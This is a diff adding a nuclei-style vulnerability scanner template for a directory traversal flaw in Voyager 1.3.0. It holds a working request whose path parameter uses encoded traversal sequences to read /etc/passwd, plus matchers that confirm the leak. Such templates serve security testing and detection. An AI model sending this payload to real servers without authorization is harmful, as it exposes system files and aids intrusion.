@@ -1,0 +1,34 @@
+id: voyager-lfi
+name: Voyager 1.3.0 - Directory Traversal
+author: mammad_rahimzada
+severity: high
+description: Voyager 1.3.0 is vulnerable to local file inclusion.
+tags:
+- voyager
+- lfi
+- vuln
+- nuclei
+references:
+- https://www.exploit-db.com/exploits/47875
+info:
+  cwe-id: CWE-22
+  cvss-score: 7.5
+  imported-from: nuclei
+requests:
+- method: GET
+  path:
+  - /admin/voyager-assets?path=.....%2F%2F%2F.....%2F%2F%2F.....%2F%2F%2F.....%2F%2F%2F.....%2F%2F%2F.....%2F%2F%2F.....%2F%2F%2F.....%2F%2F%2F.....%2F%2F%2Fetc/passwd
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: regex
+    regex:
+    - (?-ms:root:.*:0:0:)
+  - type: word
+    part: header
+    words:
+    - text/plain
+    case-insensitive: true
+  - type: status
+    status:
+    - 200
